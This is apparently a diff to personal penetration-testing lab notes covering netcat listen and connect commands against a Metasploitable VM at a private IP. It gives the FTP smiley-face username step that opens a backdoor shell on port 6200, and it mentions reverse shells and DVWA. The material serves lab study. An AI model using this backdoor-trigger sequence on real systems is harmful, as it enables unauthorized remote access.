@@ -10,3 +10,7 @@ nc -l : listen command
 nc metsploit ip ( network connect command ) port / nc 192.168.56.101 6200 
 
 > ftp meta ip then add name & :) then add password use nc meta ip and port number / ls for list
+
+> reverse shell ( remote access obtain ) 
+
+> DVWA : damn vulnerable web application 
